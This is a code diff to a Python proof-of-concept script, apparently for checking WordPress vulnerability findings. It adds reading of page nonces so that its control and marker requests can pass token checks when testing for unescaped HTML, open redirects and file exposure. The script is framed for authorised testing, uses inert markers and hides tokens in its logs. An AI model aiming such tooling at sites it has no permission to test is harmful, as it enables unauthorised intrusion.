@@ -4,11 +4,12 @@
 Use it only on systems that you are authorised to test.
 
     python poc.py --target http://host/folder/ [--user NAME] [--post-id N] [--file PATH] [--expect TEXT]
-                  [--login-step N] [--yes]
+                  [--token-page PATH] [--login-step N] [--yes]
     python poc.py --show-plan
 
 The PLAN value below is the data of this finding. The code is the same for each finding. The script logs in when the
-finding needs it, sends a control request and a marker request, and compares the answers. The markers are inert.
+finding needs it, reads a page token (nonce) from a page when the request needs one, sends a control request and a
+marker request, and compares the answers. The markers are inert.
 
 A password comes from the environment variable POC_PASSWORD or from a prompt, never from the command line.
 The script removes nothing from the target. It lists what it created.
@@ -38,7 +39,7 @@ MAX_FORMS = 50
 MAX_HIDDEN_VALUE = 512
 MAX_LOGIN_PARAMS = 40
 PLACEHOLDER = re.compile(r"\{\{([A-Z_]+)\}\}")
-REST_TOKEN = re.compile(r"[0-9a-f]{10}")
+NONCE = r"[0-9a-f]{10}(?![A-Za-z0-9_])"  # a WordPress nonce or REST token
 INPUT_OPTIONS = {"POST_ID": "--post-id", "MARKER_FILE": "--file", "EXPECT": "--expect"}
 
 
@@ -95,10 +96,11 @@ class Session:
         elif method != "GET":
             data = b""
         url = self.url(path, query)
+        shown = self.url(path)  # without the query, which can hold the page token
         try:
             request = urllib.request.Request(url, data=data, headers=headers, method=method)
             if method != "GET":
-                self.changes.append("%s %s" % (method, url))
+                self.changes.append("%s %s" % (method, shown))
             try:
                 response = self.opener.open(request, timeout=TIMEOUT)
             except urllib.error.HTTPError as error:  # a 3xx, 4xx or 5xx answer
@@ -108,7 +110,7 @@ class Session:
                         "headers": {name.lower(): value for name, value in response.headers.items()},
                         "body": response.read(MAX_BODY).decode("utf-8", "replace")}
         except (OSError, ValueError, http.client.HTTPException) as error:
-            raise PocError("The request to %s failed: %s" % (ascii(url[:200]), ascii(str(error)[:200])))
+            raise PocError("The request to %s failed: %s" % (ascii(shown[:200]), ascii(str(error)[:200])))
 
 
 # --- forms ------------------------------------------------------------------------------------------------------
@@ -150,6 +152,51 @@ def hidden_fields(page, names):
     return best["hidden"] if best and best["names"] & names else {}
 
 
+class _Inputs(html.parser.HTMLParser):
+    """The name and value of each input element of a page."""
+
+    def __init__(self):
+        super().__init__()
+        self.inputs = []
+
+    def handle_starttag(self, tag, attrs):
+        if tag == "input":
+            fields = dict(attrs)
+            self.inputs.append((fields.get("name") or "", fields.get("value") or ""))
+
+
+def input_fields(page):
+    reader = _Inputs()
+    try:
+        reader.feed(page)
+    except (AssertionError, ValueError):
+        pass
+    return reader.inputs
+
+
+def find_token(page, source):
+    """The page token that `source` describes: the first match in the page, or None.
+
+    source["kind"] is "field" (an input element), "script" (NAME: "token" in inline JavaScript, after the assignment
+    of source["object"] when there is one) or "query" (NAME=token in a link)."""
+    name = source["name"]
+    if source["kind"] == "field":
+        return next((value for field, value in input_fields(page) if field == name and re.fullmatch(NONCE, value)),
+                    None)
+    if source["kind"] == "query":
+        pattern = r"(?:[?&]|&amp;|&#0?38;)%s=(%s)" % (re.escape(name), NONCE)
+    else:
+        pattern = r"""(?<![A-Za-z0-9_$])%s["']?\s*[:=]\s*["']?(%s)""" % (re.escape(name), NONCE)
+        if source["object"]:
+            owner = re.escape(source["object"])
+            start = re.search(r"(?<![A-Za-z0-9_$])(?:var\s+%s\s*=|%s\s*=\s*\{)" % (owner, owner), page)
+            if start is None:
+                return None
+            page = page[start.end():]
+    match = re.search(pattern, page)
+    return match.group(1) if match else None
+
+
 # --- options and values -----------------------------------------------------------------------------------------
 
 class _Parser(argparse.ArgumentParser):
@@ -164,6 +211,8 @@ def read_options(argv):
     parser.add_argument("--post-id", metavar="N", help="ID of an existing post")
     parser.add_argument("--file", metavar="PATH", help="absolute path of a file on the target")
     parser.add_argument("--expect", metavar="TEXT", help="text that proves the exposure")
+    parser.add_argument("--token-page", metavar="PATH",
+                        help="page of the target that shows the page token, relative to the application")
     parser.add_argument("--login-step", metavar="N", type=int, default=1,
                         help="first login step to send; use it when the account already exists")
     parser.add_argument("--yes", action="store_true", help="do not ask before requests that can change data")
@@ -179,6 +228,10 @@ def read_inputs(plan, options):
         raise PocError("This PoC also needs: %s" % ", ".join(missing))
     if "POST_ID" in plan["inputs"] and not re.fullmatch(r"[0-9]{1,20}", options.post_id):
         raise PocError("--post-id must be a number.")
+    path = options.token_page
+    if path is not None and (path.startswith("/") or "//" in path or ".." in path
+                             or re.match(r"[A-Za-z][A-Za-z0-9+.-]*:", path)):
+        raise PocError("--token-page must be a path below the application, for example page.php.")
     return {name: given[name] for name in plan["inputs"]}
 
 
@@ -307,7 +360,19 @@ def get_token(session):
     """The WordPress REST token of the session, or None."""
     response = session.request("GET", "wp-admin/admin-ajax.php", query={"action": "rest-nonce"})
     token = response["body"].strip()
-    return token if response["status"] == 200 and REST_TOKEN.fullmatch(token) else None
+    return token if response["status"] == 200 and re.fullmatch(NONCE, token) else None
+
+
+def page_token(session, plan, path):
+    """Read the page token (nonce) from the page `path`. It is never printed."""
+    source = plan["page_token"]
+    response = session.request("GET", path)
+    token = find_token(response["body"], source)
+    if token is None:
+        raise PocError("The page %s (HTTP %s) does not show the token %s. Give the path of a page that shows it with "
+                       "--token-page." % (ascii(session.url(path)), response["status"], ascii(source["name"])))
+    say("  page token %s read from %s" % (ascii(source["name"]), ascii(session.url(path))))
+    return token
 
 
 def send_request(session, plan, values):
@@ -339,6 +404,8 @@ def check_result(plan, values, control, marker):
         return True, "The marker element is unescaped in an HTML answer (HTTP %s)." % status
     if check == "redirect":
         location = marker["headers"].get("location", "")
+        if values.get("TOKEN"):
+            location = location.replace(values["TOKEN"], "(token)")
         if 300 <= status < 400 and location.startswith(values["MARKER_URL"]):
             return True, "HTTP %s redirects to the marker address." % status
         return False, "No redirect to the marker address (HTTP %s, Location %s)." % (status, ascii(location[:80]))
@@ -406,7 +473,10 @@ def run(plan, options):
         if plan["rest_token"] and account:
             session.token = get_token(session)
             say("  WordPress REST token %s" % ("received" if session.token else "not received"))
-        else:
+        if plan["page_token"]:
+            path = plan["page_token"]["path"] if options.token_page is None else options.token_page
+            inputs["TOKEN"] = page_token(session, plan, path)  # the same in the control and the marker request
+        elif not (plan["rest_token"] and account):
             say("  not needed")
         say("[4/6] Requests")
         control_values, marker_values = make_values(plan, inputs)
